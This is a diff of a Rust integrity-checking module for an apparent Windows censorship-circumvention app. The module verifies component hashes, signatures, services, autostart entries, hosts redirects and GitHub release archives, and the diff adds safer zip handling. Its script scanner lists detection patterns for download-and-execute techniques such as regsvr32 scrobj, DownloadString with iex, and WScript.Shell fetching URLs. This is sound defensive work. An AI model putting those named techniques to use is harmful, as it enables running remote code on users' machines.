@@ -8,8 +8,8 @@
 //! * цифровые подписи драйверов и исполняемых файлов;
 //! * службы и драйверы (zapret, WinDivert): запускаются ли они из папки Бунта и подписаны ли;
 //! * автозапуск Бунта (реестр и планировщик) и записи hosts, которые перенаправляют нужные сайты;
-//! * сверку с оригинальным релизом на GitHub: она не зависит от файлов на диске, поэтому ловит
-//!   и подмену самого списка хешей.
+//! * сверку с оригинальным релизом на GitHub только после совпадения SHA-256 digest архива: она не зависит
+//!   от файлов на диске, поэтому ловит и подмену самого списка хешей.
 //!
 //! Злоумышленник с правами администратора может подменить и список хешей, поэтому для полной
 //! уверенности есть сверка с GitHub.
@@ -26,7 +26,16 @@ const MANIFEST: &str = ".bunt-manifest.json";
 /// Файлы, которые меняются при обычной работе, в хеши не входят.
 fn skipped(rel: &str) -> bool {
     let r = rel.replace('\\', "/").to_lowercase();
-    r == MANIFEST || r.starts_with("logs/") || r.contains("__pycache__/") || r.ends_with(".pyc") || r == "winws.log" || r == "lists/ipset-all.txt" || r == "lists/ipset-all.txt.backup" || r == "bin/active_discord_udp.bin" || r == "bin/active_game_udp.bin" || r.ends_with("-user.txt")
+    r == MANIFEST
+        || r.starts_with("logs/")
+        || r.contains("__pycache__/")
+        || r.ends_with(".pyc")
+        || r == "winws.log"
+        || r == "lists/ipset-all.txt"
+        || r == "lists/ipset-all.txt.backup"
+        || r == "bin/active_discord_udp.bin"
+        || r == "bin/active_game_udp.bin"
+        || r.ends_with("-user.txt")
 }
 
 pub(crate) fn hash_file(path: &Path) -> Result<String, String> {
@@ -67,8 +76,7 @@ fn hash_dir(dir: &Path) -> Result<BTreeMap<String, String>, String> {
 /// Записывает список хешей для только что установленного компонента.
 pub fn write_manifest(dir: &Path) -> Result<(), String> {
     let files = hash_dir(dir)?;
-    let text = serde_json::to_string_pretty(&serde_json::json!({ "files": files })).map_err(|e| e.to_string())?;
-    fs::write(dir.join(MANIFEST), text).map_err(|e| e.to_string())
+    crate::atomic_file::write_json(&dir.join(MANIFEST), &serde_json::json!({ "files": files }))
 }
 
 #[derive(Serialize)]
@@ -84,7 +92,13 @@ pub struct Item {
 }
 
 fn item(title: &str, state: &str, note: Option<String>) -> Item {
-    Item { group: String::new(), comp: String::new(), title: title.to_string(), state: state.to_string(), note }
+    Item {
+        group: String::new(),
+        comp: String::new(),
+        title: title.to_string(),
+        state: state.to_string(),
+        note,
+    }
 }
 
 fn tag(id: &str, mut list: Vec<Item>) -> Vec<Item> {
@@ -103,11 +117,17 @@ fn grouped(group: &str, mut list: Vec<Item>) -> Vec<Item> {
     list
 }
 
-const EXEC_EXT: [&str; 14] = ["exe", "dll", "sys", "bat", "cmd", "ps1", "vbs", "js", "wsf", "scr", "lnk", "msi", "com", "jar"];
+const EXEC_EXT: [&str; 14] = [
+    "exe", "dll", "sys", "bat", "cmd", "ps1", "vbs", "js", "wsf", "scr", "lnk", "msi", "com", "jar",
+];
 const SCRIPT_EXT: [&str; 6] = ["bat", "cmd", "ps1", "vbs", "js", "wsf"];
 
 fn ext_of(rel: &str) -> String {
-    rel.rsplit('.').next().filter(|e| !e.contains('/')).unwrap_or("").to_lowercase()
+    rel.rsplit('.')
+        .next()
+        .filter(|e| !e.contains('/'))
+        .unwrap_or("")
+        .to_lowercase()
 }
 
 /// Файл, который может что-то выполнить.
@@ -143,7 +163,9 @@ pub(crate) fn suspicious(text: &str) -> Vec<&'static str> {
     if has("regsvr32") && (has("/i:http") || has("scrobj")) {
         out.push("regsvr32 запускает код из сети");
     }
-    if (has("downloadstring") || has("downloadfile") || has("invoke-webrequest")) && (has("iex") || has("invoke-expression") || has("start-process")) {
+    if (has("downloadstring") || has("downloadfile") || has("invoke-webrequest"))
+        && (has("iex") || has("invoke-expression") || has("start-process"))
+    {
         out.push("скачивание и запуск кода");
     }
     if has("wscript.shell") && (has("http:") || has("https:")) {
@@ -157,7 +179,11 @@ pub(crate) fn suspicious(text: &str) -> Vec<&'static str> {
 
 fn names(list: &[String]) -> String {
     let shown: Vec<&str> = list.iter().take(3).map(|s| s.as_str()).collect();
-    let more = if list.len() > 3 { format!(" и ещё {}", list.len() - 3) } else { String::new() };
+    let more = if list.len() > 3 {
+        format!(" и ещё {}", list.len() - 3)
+    } else {
+        String::new()
+    };
     format!("{}{}", shown.join(", "), more)
 }
 
@@ -179,9 +205,21 @@ fn diff_dir(dir: &Path) -> Result<Option<Diff>, String> {
     let Some(saved) = saved else { return Ok(None) };
     Ok(Some(Diff {
         saved: saved.len(),
-        changed: saved.iter().filter(|(k, v)| current.get(*k).map(|c| c != *v).unwrap_or(false)).map(|(k, _)| k.clone()).collect(),
-        missing: saved.keys().filter(|k| !current.contains_key(*k)).cloned().collect(),
-        added: current.keys().filter(|k| !saved.contains_key(*k)).cloned().collect(),
+        changed: saved
+            .iter()
+            .filter(|(k, v)| current.get(*k).map(|c| c != *v).unwrap_or(false))
+            .map(|(k, _)| k.clone())
+            .collect(),
+        missing: saved
+            .keys()
+            .filter(|k| !current.contains_key(*k))
+            .cloned()
+            .collect(),
+        added: current
+            .keys()
+            .filter(|k| !saved.contains_key(*k))
+            .cloned()
+            .collect(),
     }))
 }
 
@@ -190,20 +228,32 @@ fn check_files(label: &str, dir: &Path) -> Vec<Item> {
     let title = format!("{label}: хеши файлов");
     let diff = match diff_dir(dir) {
         Ok(d) => d,
-        Err(e) => return vec![item(&title, "bad", Some(format!("Не удалось прочитать файлы: {e}")))],
+        Err(e) => {
+            return vec![item(
+                &title,
+                "bad",
+                Some(format!("Не удалось прочитать файлы: {e}")),
+            )]
+        }
     };
     let Some(d) = diff else {
-        let _ = write_manifest(dir);
         return vec![item(
             &title,
-            "info",
-            Some("Список хешей создан сейчас по текущим файлам (компонент поставлен до появления проверки). Дальше проверка сравнивает файлы с ним. Для полной уверенности переустановите компонент или нажмите «Сверить с GitHub».".into()),
+            "warn",
+            Some("Корректный список хешей отсутствует, поэтому локально подтвердить целостность файлов нельзя. Эталон не создаётся из текущих файлов, так как они могут быть изменены. Переустановите компонент или нажмите «Сверить с GitHub».".into()),
         )];
     };
 
     let mut out = Vec::new();
     if d.changed.is_empty() && d.missing.is_empty() {
-        out.push(item(&title, "ok", Some(format!("Проверено файлов: {}. Всё совпадает с установкой.", d.saved))));
+        out.push(item(
+            &title,
+            "ok",
+            Some(format!(
+                "Проверено файлов: {}. Всё совпадает с установкой.",
+                d.saved
+            )),
+        ));
     } else {
         let mut parts = Vec::new();
         if !d.changed.is_empty() {
@@ -212,14 +262,26 @@ fn check_files(label: &str, dir: &Path) -> Vec<Item> {
         if !d.missing.is_empty() {
             parts.push(format!("пропали: {}", names(&d.missing)));
         }
-        out.push(item(&title, "bad", Some(format!("{}. Переустановите компонент.", parts.join("; ")))));
+        out.push(item(
+            &title,
+            "bad",
+            Some(format!("{}. Переустановите компонент.", parts.join("; "))),
+        ));
     }
-    let (exec, other): (Vec<String>, Vec<String>) = d.added.iter().cloned().partition(|f| is_executable(f));
+    let (exec, other): (Vec<String>, Vec<String>) =
+        d.added.iter().cloned().partition(|f| is_executable(f));
     if !exec.is_empty() {
         out.push(item(&format!("{label}: новые исполняемые файлы"), "bad", Some(format!("Появились файлы, которых не было при установке и которые могут что-то запускать: {}. Если вы их не добавляли, это может быть вирус.", names(&exec)))));
     }
     if !other.is_empty() {
-        out.push(item(&format!("{label}: лишние файлы"), "warn", Some(format!("Появились файлы, которых не было при установке: {}.", names(&other)))));
+        out.push(item(
+            &format!("{label}: лишние файлы"),
+            "warn",
+            Some(format!(
+                "Появились файлы, которых не было при установке: {}.",
+                names(&other)
+            )),
+        ));
     }
     out
 }
@@ -230,7 +292,8 @@ fn check_files(label: &str, dir: &Path) -> Vec<Item> {
 fn check_scripts(label: &str, dir: &Path) -> Option<Item> {
     let title = format!("{label}: скрипты");
     let diff = diff_dir(dir).ok().flatten()?;
-    let unverified: std::collections::BTreeSet<&String> = diff.changed.iter().chain(diff.added.iter()).collect();
+    let unverified: std::collections::BTreeSet<&String> =
+        diff.changed.iter().chain(diff.added.iter()).collect();
     let (mut count, mut checked, mut bad) = (0usize, 0usize, Vec::new());
     let mut stack = vec![dir.to_path_buf()];
     while let Some(d) = stack.pop() {
@@ -241,17 +304,23 @@ fn check_scripts(label: &str, dir: &Path) -> Option<Item> {
                 stack.push(p);
                 continue;
             }
-            let Ok(rel) = p.strip_prefix(dir) else { continue };
+            let Ok(rel) = p.strip_prefix(dir) else {
+                continue;
+            };
             let rel = rel.display().to_string().replace('\\', "/");
             if !is_script(&rel) {
                 continue;
             }
             count += 1;
-            if !unverified.contains(&rel) || e.metadata().map(|m| m.len() > 2_000_000).unwrap_or(true) {
+            if !unverified.contains(&rel)
+                || e.metadata().map(|m| m.len() > 2_000_000).unwrap_or(true)
+            {
                 continue;
             }
             checked += 1;
-            let text = fs::read(&p).map(|b| String::from_utf8_lossy(&b).to_string()).unwrap_or_default();
+            let text = fs::read(&p)
+                .map(|b| String::from_utf8_lossy(&b).to_string())
+                .unwrap_or_default();
             let hits = suspicious(&text);
             if !hits.is_empty() {
                 bad.push(format!("{rel} ({})", hits.join(", ")));
@@ -262,7 +331,11 @@ fn check_scripts(label: &str, dir: &Path) -> Option<Item> {
         return None;
     }
     Some(if bad.is_empty() {
-        let tail = if checked == 0 { "все совпадают с хешами установки".to_string() } else { format!("{checked} новых или изменённых просмотрено, опасных команд нет") };
+        let tail = if checked == 0 {
+            "все совпадают с хешами установки".to_string()
+        } else {
+            format!("{checked} новых или изменённых просмотрено, опасных команд нет")
+        };
         item(&title, "ok", Some(format!("Скриптов: {count}, {tail}.")))
     } else {
         item(&title, "bad", Some(format!("В новых или изменённых скриптах есть подозрительные команды: {}. Если вы их не писали сами, это может быть вирус.", names(&bad))))
@@ -284,7 +357,7 @@ fn signature(path: &Path) -> Option<(String, String)> {
             .ok()?;
         let text = String::from_utf8_lossy(&o.stdout).trim().to_string();
         let (status, subject) = text.split_once('|')?;
-        return Some((status.to_string(), subject.to_string()));
+        Some((status.to_string(), subject.to_string()))
     }
     #[cfg(not(windows))]
     {
@@ -296,13 +369,21 @@ fn signature(path: &Path) -> Option<(String, String)> {
 fn signer_name(subject: &str) -> String {
     subject
         .split(',')
-        .find_map(|p| p.trim().strip_prefix("CN=").map(|s| s.trim_matches('"').to_string()))
+        .find_map(|p| {
+            p.trim()
+                .strip_prefix("CN=")
+                .map(|s| s.trim_matches('"').to_string())
+        })
         .unwrap_or_else(|| subject.to_string())
 }
 
 fn check_signature(label: &str, file: &str, path: &Path) -> Option<Item> {
     if !path.exists() {
-        return Some(item(&format!("{label}: подпись {file}"), "bad", Some("Файл не найден.".into())));
+        return Some(item(
+            &format!("{label}: подпись {file}"),
+            "bad",
+            Some("Файл не найден.".into()),
+        ));
     }
     let (status, subject) = signature(path)?;
     let title = format!("{label}: подпись {file}");
@@ -322,6 +403,7 @@ fn norm_path(p: &str) -> String {
 }
 
 /// Путь к программе из командной строки: в кавычках или до первого .exe.
+#[cfg_attr(not(windows), allow(dead_code))]
 pub(crate) fn exe_of_command(cmd: &str) -> String {
     let c = cmd.trim();
     if let Some(r) = c.strip_prefix('"') {
@@ -335,17 +417,29 @@ pub(crate) fn exe_of_command(cmd: &str) -> String {
 }
 
 /// Значение из вывода `reg query ... /v Имя`.
+#[cfg_attr(not(windows), allow(dead_code))]
 pub(crate) fn reg_value(text: &str) -> Option<String> {
-    let line = text.lines().find(|l| l.contains("REG_SZ") || l.contains("REG_EXPAND_SZ"))?;
-    let (_, v) = line.split_once("REG_SZ").or_else(|| line.split_once("REG_EXPAND_SZ"))?;
+    let line = text
+        .lines()
+        .find(|l| l.contains("REG_SZ") || l.contains("REG_EXPAND_SZ"))?;
+    let (_, v) = line
+        .split_once("REG_SZ")
+        .or_else(|| line.split_once("REG_EXPAND_SZ"))?;
     Some(v.trim().to_string())
 }
 
 /// Команда из XML задачи планировщика.
+#[cfg_attr(not(windows), allow(dead_code))]
 pub(crate) fn task_command(xml: &str) -> Option<String> {
     let s = xml.find("<Command>")? + "<Command>".len();
     let e = xml[s..].find("</Command>")? + s;
-    Some(xml[s..e].replace("&quot;", "\"").replace("&amp;", "&").trim().to_string())
+    Some(
+        xml[s..e]
+            .replace("&quot;", "\"")
+            .replace("&amp;", "&")
+            .trim()
+            .to_string(),
+    )
 }
 
 fn check_autostart() -> Vec<Item> {
@@ -353,8 +447,19 @@ fn check_autostart() -> Vec<Item> {
     let mut out = Vec::new();
     #[cfg(windows)]
     {
-        let me = std::env::current_exe().map(|p| norm_path(&p.display().to_string())).unwrap_or_default();
-        let run = crate::settings::run_hidden("reg", &["query", r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run", "/v", "Bunt"]).and_then(|t| reg_value(&t));
+        let me = std::env::current_exe()
+            .map(|p| norm_path(&p.display().to_string()))
+            .unwrap_or_default();
+        let run = crate::settings::run_hidden(
+            "reg",
+            &[
+                "query",
+                r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run",
+                "/v",
+                "Bunt",
+            ],
+        )
+        .and_then(|t| reg_value(&t));
         if let Some(v) = run {
             let exe = exe_of_command(&v);
             out.push(if norm_path(&exe) == me {
@@ -363,7 +468,11 @@ fn check_autostart() -> Vec<Item> {
                 item("Автозапуск Бунта (реестр)", "bad", Some(format!("Запись «Bunt» в автозапуске указывает на другой файл: {exe}. Это может быть подмена. Выключите и снова включите автозапуск в настройках.")))
             });
         }
-        let task = crate::settings::run_hidden("schtasks", &["/Query", "/TN", crate::settings::TASK_NAME, "/XML"]).and_then(|t| task_command(&t));
+        let task = crate::settings::run_hidden(
+            "schtasks",
+            &["/Query", "/TN", crate::settings::TASK_NAME, "/XML"],
+        )
+        .and_then(|t| task_command(&t));
         if let Some(cmd) = task {
             let exe = exe_of_command(&cmd);
             out.push(if norm_path(&exe) == me {
@@ -377,10 +486,18 @@ fn check_autostart() -> Vec<Item> {
 }
 
 /// Путь из ImagePath службы: без кавычек и префикса `\??\`, до .exe или .sys.
+#[cfg_attr(not(windows), allow(dead_code))]
 pub(crate) fn image_path(v: &str) -> String {
-    let v = v.trim().trim_start_matches('"').trim_start_matches("\\??\\");
+    let v = v
+        .trim()
+        .trim_start_matches('"')
+        .trim_start_matches("\\??\\");
     let low = v.to_lowercase();
-    let end = [".exe", ".sys"].iter().filter_map(|e| low.find(e).map(|i| i + e.len())).min().unwrap_or(v.len());
+    let end = [".exe", ".sys"]
+        .iter()
+        .filter_map(|e| low.find(e).map(|i| i + e.len()))
+        .min()
+        .unwrap_or(v.len());
     v[..end].to_string()
 }
 
@@ -391,7 +508,11 @@ fn service_path(name: &str) -> Option<String> {
 
 fn check_services() -> Vec<Item> {
     let mut out = Vec::new();
-    for (name, title) in [("zapret", "Служба zapret"), ("WinDivert", "Драйвер WinDivert"), ("WinDivert14", "Драйвер WinDivert 1.4")] {
+    for (name, title) in [
+        ("zapret", "Служба zapret"),
+        ("WinDivert", "Драйвер WinDivert"),
+        ("WinDivert14", "Драйвер WinDivert 1.4"),
+    ] {
         if !crate::zapret::service_exists(name) {
             continue;
         }
@@ -405,7 +526,11 @@ fn check_services() -> Vec<Item> {
             } else {
                 ("bad", "Драйвер загружен не из папки Бунта. Если это не остатки другого запрета, это может быть подмена драйвера.")
             };
-            out.push(item(title, state, Some(format!("Запускается из {path}. {hint}"))));
+            out.push(item(
+                title,
+                state,
+                Some(format!("Запускается из {path}. {hint}")),
+            ));
             continue;
         }
         match signature(Path::new(&path)) {
@@ -420,7 +545,20 @@ fn check_services() -> Vec<Item> {
 }
 
 /// Сайты, подмена которых через hosts ломает или перехватывает работу запретов.
-const WATCHED: [&str; 12] = ["discord", "youtube", "googlevideo", "ytimg", "ggpht", "youtu.be", "telegram", "t.me", "github", "githubusercontent", "gstatic", "google"];
+const WATCHED: [&str; 12] = [
+    "discord",
+    "youtube",
+    "googlevideo",
+    "ytimg",
+    "ggpht",
+    "youtu.be",
+    "telegram",
+    "t.me",
+    "github",
+    "githubusercontent",
+    "gstatic",
+    "google",
+];
 
 /// Записи hosts вне блока Бунта, которые перенаправляют наблюдаемые сайты.
 pub(crate) fn foreign_hosts(text: &str) -> Vec<String> {
@@ -430,7 +568,10 @@ pub(crate) fn foreign_hosts(text: &str) -> Vec<String> {
         let mut parts = line.split_whitespace();
         let Some(ip) = parts.next() else { continue };
         let names: Vec<&str> = parts.collect();
-        if names.is_empty() || ip.starts_with("127.") && names.iter().all(|n| *n == "localhost") || ip == "::1" {
+        if names.is_empty()
+            || ip.starts_with("127.") && names.iter().all(|n| *n == "localhost")
+            || ip == "::1"
+        {
             continue;
         }
         for n in names {
@@ -458,7 +599,10 @@ fn check_hosts() -> Option<Item> {
 fn check_self() -> Option<Item> {
     let exe = std::env::current_exe().ok()?;
     let title = "Сам Бунт";
-    let hash = hash_file(&exe).ok().map(|h| format!(" SHA-256: {}…", &h[..16])).unwrap_or_default();
+    let hash = hash_file(&exe)
+        .ok()
+        .map(|h| format!(" SHA-256: {}…", &h[..16]))
+        .unwrap_or_default();
     Some(match signature(&exe) {
         Some((st, subject)) if st == "Valid" => item(title, "ok", Some(format!("Подписан: {}.{hash}", signer_name(&subject)))),
         Some((st, _)) if st == "HashMismatch" => item(title, "bad", Some("Файл Бунта изменён после подписания. Скачайте Бунт заново с GitHub.".into())),
@@ -467,13 +611,24 @@ fn check_self() -> Option<Item> {
 }
 
 fn component_checks(id: &str, label: &str, dir: &Path, sigs: &[(&str, &str)], out: &mut Vec<Item>) {
-    out.extend(grouped("Файлы компонентов", tag(id, check_files(label, dir))));
+    out.extend(grouped(
+        "Файлы компонентов",
+        tag(id, check_files(label, dir)),
+    ));
     if let Some(i) = check_scripts(label, dir) {
-        out.push(Item { group: "Скрипты".into(), comp: id.into(), ..i });
+        out.push(Item {
+            group: "Скрипты".into(),
+            comp: id.into(),
+            ..i
+        });
     }
     for (file, rel) in sigs {
         if let Some(i) = check_signature(label, file, &dir.join(rel)) {
-            out.push(Item { group: "Подписи".into(), comp: id.into(), ..i });
+            out.push(Item {
+                group: "Подписи".into(),
+                comp: id.into(),
+                ..i
+            });
         }
     }
 }
@@ -484,43 +639,92 @@ fn run_check() -> Vec<Item> {
     if let Ok(dir) = crate::modules::active_dir("discord") {
         any = true;
         // у Flowseal теперь winws2.exe, в старых версиях winws.exe
-        let (exe, exe_rel) = if dir.join("bin/winws2.exe").exists() { ("winws2.exe", "bin/winws2.exe") } else { ("winws.exe", "bin/winws.exe") };
-        component_checks("discord", "Запрет Discord и YouTube", &dir, &[(exe, exe_rel), ("WinDivert64.sys", "bin/WinDivert64.sys")], &mut out);
+        let (exe, exe_rel) = if dir.join("bin/winws2.exe").exists() {
+            ("winws2.exe", "bin/winws2.exe")
+        } else {
+            ("winws.exe", "bin/winws.exe")
+        };
+        component_checks(
+            "discord",
+            "Запрет Discord и YouTube",
+            &dir,
+            &[(exe, exe_rel), ("WinDivert64.sys", "bin/WinDivert64.sys")],
+            &mut out,
+        );
     }
     if let Ok(dir) = crate::modules::active_dir("telegram") {
         any = true;
         component_checks("telegram", "Запрет Telegram", &dir, &[], &mut out);
         if let Some(py) = crate::telegram::runtime_python() {
             if let Some(i) = check_signature("Встроенный Python", "python.exe", &py) {
-                out.push(Item { group: "Подписи".into(), comp: "telegram".into(), ..i });
+                out.push(Item {
+                    group: "Подписи".into(),
+                    comp: "telegram".into(),
+                    ..i
+                });
             }
         }
     }
     if let Ok(dir) = crate::modules::active_dir("fptn") {
         any = true;
-        component_checks("fptn", "FPTN", &dir, &[("fptn-client-cli.exe", "fptn-client-cli.exe"), ("wintun.dll", "wintun.dll")], &mut out);
+        component_checks(
+            "fptn",
+            "FPTN",
+            &dir,
+            &[
+                ("fptn-client-cli.exe", "fptn-client-cli.exe"),
+                ("wintun.dll", "wintun.dll"),
+            ],
+            &mut out,
+        );
     }
     if let Ok(dir) = crate::modules::active_dir("wg") {
         any = true;
-        component_checks("wg", "WireGuard / AmneziaWG", &dir, &[(crate::wg::EXE, crate::wg::EXE), (crate::wg::TOOL, crate::wg::TOOL)], &mut out);
+        component_checks(
+            "wg",
+            "WireGuard / AmneziaWG",
+            &dir,
+            &[
+                (crate::wg::EXE, crate::wg::EXE),
+                (crate::wg::TOOL, crate::wg::TOOL),
+            ],
+            &mut out,
+        );
     }
-    for (id, label) in [("vless", "VLESS (Xray-core)"), ("proxy", "Proxy (Xray-core)")] {
+    for (id, label) in [
+        ("vless", "VLESS (Xray-core)"),
+        ("proxy", "Proxy (Xray-core)"),
+    ] {
         if let Ok(dir) = crate::modules::active_dir(id) {
             any = true;
-            let sigs: &[(&str, &str)] = if dir.join("wintun.dll").is_file() { &[("wintun.dll", "wintun.dll")] } else { &[] };
+            let sigs: &[(&str, &str)] = if dir.join("wintun.dll").is_file() {
+                &[("wintun.dll", "wintun.dll")]
+            } else {
+                &[]
+            };
             component_checks(id, label, &dir, sigs, &mut out);
         }
     }
     if !any {
-        out.push(item("Компоненты", "info", Some("Нет установленных компонентов для проверки.".into())));
+        out.push(item(
+            "Компоненты",
+            "info",
+            Some("Нет установленных компонентов для проверки.".into()),
+        ));
     }
     out.extend(grouped("Службы и драйверы", check_services()));
     out.extend(grouped("Автозапуск и система", check_autostart()));
     if let Some(i) = check_hosts() {
-        out.push(Item { group: "Автозапуск и система".into(), ..i });
+        out.push(Item {
+            group: "Автозапуск и система".into(),
+            ..i
+        });
     }
     if let Some(i) = check_self() {
-        out.push(Item { group: "Автозапуск и система".into(), ..i });
+        out.push(Item {
+            group: "Автозапуск и система".into(),
+            ..i
+        });
     }
     out
 }
@@ -528,53 +732,191 @@ fn run_check() -> Vec<Item> {
 /// Проверка целостности установленных компонентов.
 #[tauri::command]
 pub async fn integrity_check() -> Result<Vec<Item>, String> {
-    tauri::async_runtime::spawn_blocking(run_check).await.map_err(|e| e.to_string())
+    tauri::async_runtime::spawn_blocking(run_check)
+        .await
+        .map_err(|e| e.to_string())
 }
 
 /// Хеши файлов из zip-архива релиза, прямо из памяти. Вложенная общая папка (как у zipball) отбрасывается.
-fn hash_zip(bytes: &[u8]) -> Result<BTreeMap<String, String>, String> {
-    let mut archive = zip::ZipArchive::new(std::io::Cursor::new(bytes)).map_err(|e| format!("Архив повреждён: {e}"))?;
+fn hash_zip(
+    bytes: &[u8],
+    limits: crate::modules::ArchiveLimits,
+) -> Result<BTreeMap<String, String>, String> {
+    let archive_size =
+        u64::try_from(bytes.len()).map_err(|_| "Размер архива не помещается в u64")?;
+    if archive_size > limits.max_archive_bytes {
+        return Err(format!(
+            "Архив превышает лимит {} МиБ.",
+            limits.max_archive_bytes / (1024 * 1024)
+        ));
+    }
+    let mut archive = zip::ZipArchive::new(std::io::Cursor::new(bytes))
+        .map_err(|e| format!("Архив повреждён: {e}"))?;
+    if archive.len() > limits.max_entries {
+        return Err(format!(
+            "В архиве слишком много записей (лимит {}).",
+            limits.max_entries
+        ));
+    }
     let mut files: Vec<(String, String)> = Vec::new();
+    let mut seen = std::collections::HashSet::new();
+    let mut declared_total = 0u64;
+    let mut actual_total = 0u64;
     for i in 0..archive.len() {
         let mut entry = archive.by_index(i).map_err(|e| e.to_string())?;
-        if entry.is_dir() {
-            continue;
-        }
+        let rel_name = crate::modules::safe_zip_rel_path(entry.name())?;
         let Some(name) = entry.enclosed_name() else {
             return Err("В архиве небезопасный путь".into());
         };
+        if name != rel_name {
+            return Err("В архиве неоднозначный путь".into());
+        }
+        if !seen.insert(name.to_string_lossy().replace('\\', "/").to_lowercase()) {
+            return Err("В архиве повторяется путь файла".into());
+        }
+        if let Some(mode) = entry.unix_mode() {
+            let kind = mode & 0o170000;
+            if kind != 0 && kind != 0o100000 && kind != 0o040000 {
+                return Err("В архиве обнаружена ссылка или специальный файл".into());
+            }
+        }
+        if entry.is_dir() {
+            if entry.size() != 0 {
+                return Err("В ZIP-каталоге указан неожиданный размер".into());
+            }
+            continue;
+        }
+        let expected_size = entry.size();
+        if expected_size > limits.max_file_bytes {
+            return Err(format!(
+                "Файл в архиве превышает лимит {} МиБ.",
+                limits.max_file_bytes / (1024 * 1024)
+            ));
+        }
+        declared_total = declared_total
+            .checked_add(expected_size)
+            .ok_or("Переполнение размера распаковки")?;
+        if declared_total > limits.max_unpacked_bytes {
+            return Err(format!(
+                "Архив распаковывается более чем в {} МиБ.",
+                limits.max_unpacked_bytes / (1024 * 1024)
+            ));
+        }
         let rel = name.display().to_string().replace('\\', "/");
         let mut h = Sha256::new();
+        let mut file_total = 0u64;
         let mut buf = [0u8; 64 * 1024];
         loop {
             let n = entry.read(&mut buf).map_err(|e| e.to_string())?;
             if n == 0 {
                 break;
             }
+            file_total = file_total
+                .checked_add(n as u64)
+                .ok_or("Переполнение размера файла")?;
+            actual_total = actual_total
+                .checked_add(n as u64)
+                .ok_or("Переполнение размера распаковки")?;
+            if file_total > expected_size
+                || file_total > limits.max_file_bytes
+                || actual_total > limits.max_unpacked_bytes
+            {
+                return Err("Фактический объём чтения архива превысил безопасный лимит".into());
+            }
             h.update(&buf[..n]);
+        }
+        if file_total != expected_size {
+            return Err("Размер файла в ZIP не совпадает с заголовком".into());
         }
         files.push((rel, hex::encode(h.finalize())));
     }
-    let first: std::collections::BTreeSet<&str> = files.iter().filter_map(|(p, _)| p.split('/').next()).collect();
+    let first: std::collections::BTreeSet<&str> = files
+        .iter()
+        .filter_map(|(p, _)| p.split('/').next())
+        .collect();
     let strip = first.len() == 1 && files.iter().all(|(p, _)| p.contains('/'));
     Ok(files
         .into_iter()
-        .map(|(p, h)| (if strip { p.split_once('/').map(|x| x.1.to_string()).unwrap_or(p) } else { p }, h))
+        .map(|(p, h)| {
+            (
+                if strip {
+                    p.split_once('/').map(|x| x.1.to_string()).unwrap_or(p)
+                } else {
+                    p
+                },
+                h,
+            )
+        })
         .filter(|(p, _)| !skipped(p))
         .collect())
 }
 
 async fn verify_online() -> Vec<Item> {
     let mut out = Vec::new();
-    for (id, label) in [("discord", "Запрет Discord и YouTube"), ("telegram", "Запрет Telegram"), ("vless", "VLESS (Xray-core)"), ("proxy", "Proxy (Xray-core)")] {
+    for (id, label) in [
+        ("discord", "Запрет Discord и YouTube"),
+        ("telegram", "Запрет Telegram"),
+        ("vless", "VLESS (Xray-core)"),
+        ("proxy", "Proxy (Xray-core)"),
+    ] {
         if crate::modules::active_dir(id).is_ok() {
-            out.extend(grouped("Сверка с GitHub", tag(id, verify_one(id, label).await)));
+            out.extend(grouped(
+                "Сверка с GitHub",
+                tag(id, verify_one(id, label).await),
+            ));
+        }
+    }
+    for (id, label) in [("fptn", "FPTN"), ("wg", "WireGuard / AmneziaWG")] {
+        if crate::modules::active_dir(id).is_ok() {
+            out.push(online_unsupported_notice(id, label));
         }
     }
     if out.is_empty() {
-        out.push(item("Компоненты", "info", Some("Нет установленных компонентов для проверки.".into())));
+        out.push(item(
+            "Компоненты",
+            "info",
+            Some("Нет установленных компонентов для проверки.".into()),
+        ));
     }
     out
+}
+
+fn online_unsupported_notice(id: &str, label: &str) -> Item {
+    Item {
+        group: "Сверка с GitHub".into(),
+        comp: id.into(),
+        title: format!("{label}: online-сверка не поддерживается"),
+        state: "warn".into(),
+        note: Some("Online-сверка установленных файлов с релизом GitHub не выполнялась: формат релиза (ZIP-установщик или MSI) не соответствует развёрнутым файлам. Доступны только локальная проверка manifest и цифровых подписей отдельных файлов.".into()),
+    }
+}
+
+#[derive(Debug, PartialEq, Eq)]
+enum ArchiveTrust {
+    Verified,
+    Unverified,
+    Mismatch,
+}
+
+fn archive_trust(bytes: &[u8], digest: Option<&str>) -> ArchiveTrust {
+    let Some(expected) = digest.and_then(|d| d.strip_prefix("sha256:")) else {
+        return ArchiveTrust::Unverified;
+    };
+    if hex::encode(Sha256::digest(bytes)).eq_ignore_ascii_case(expected) {
+        ArchiveTrust::Verified
+    } else {
+        ArchiveTrust::Mismatch
+    }
+}
+
+fn online_digest_unavailable_notice(id: &str, label: &str) -> Item {
+    Item {
+        group: "Сверка с GitHub".into(),
+        comp: id.into(),
+        title: format!("{label}: сверка не подтверждена SHA-256 digest"),
+        state: "warn".into(),
+        note: Some("GitHub API не сообщил поддерживаемый SHA-256 digest. Архив загружен по HTTPS, но его целостность криптографически не подтверждена; сравнение архива с установленными файлами не выполнялось. Это не означает, что файлы совпадают.".into()),
+    }
 }
 
 async fn verify_one(id: &'static str, label: &str) -> Vec<Item> {
@@ -582,7 +924,10 @@ async fn verify_one(id: &'static str, label: &str) -> Vec<Item> {
     let Ok(dir) = crate::modules::active_dir(id) else {
         return Vec::new();
     };
-    let version = dir.file_name().map(|n| n.to_string_lossy().to_string()).unwrap_or_default();
+    let version = dir
+        .file_name()
+        .map(|n| n.to_string_lossy().to_string())
+        .unwrap_or_default();
 
     // Тег релиза бывает с «v» и без неё
     let mut release = None;
@@ -593,50 +938,84 @@ async fn verify_one(id: &'static str, label: &str) -> Vec<Item> {
         }
     }
     let Some(release) = release else {
-        return vec![item(&title, "warn", Some(format!("Не нашёл на GitHub релиз версии {version} или нет связи. Сверка не выполнена.")))];
+        return vec![item(
+            &title,
+            "warn",
+            Some(format!(
+                "Не нашёл на GitHub релиз версии {version} или нет связи. Сверка не выполнена."
+            )),
+        )];
     };
     let (url, digest) = match crate::modules::archive_for(id, &release) {
         Ok(x) => x,
         Err(e) => return vec![item(&title, "warn", Some(e))],
     };
-    let bytes = match crate::modules::download_bytes(&url).await {
+    let limits = crate::modules::archive_limits(id);
+    let bytes = match crate::modules::download_bytes(&url, limits.max_archive_bytes).await {
         Ok(b) => b,
-        Err(e) => return vec![item(&title, "warn", Some(format!("{e}. Сверка не выполнена.")))],
-    };
-    // Эталон надёжен, только если архив совпал с хешем, который сообщает GitHub
-    let mut weak = false;
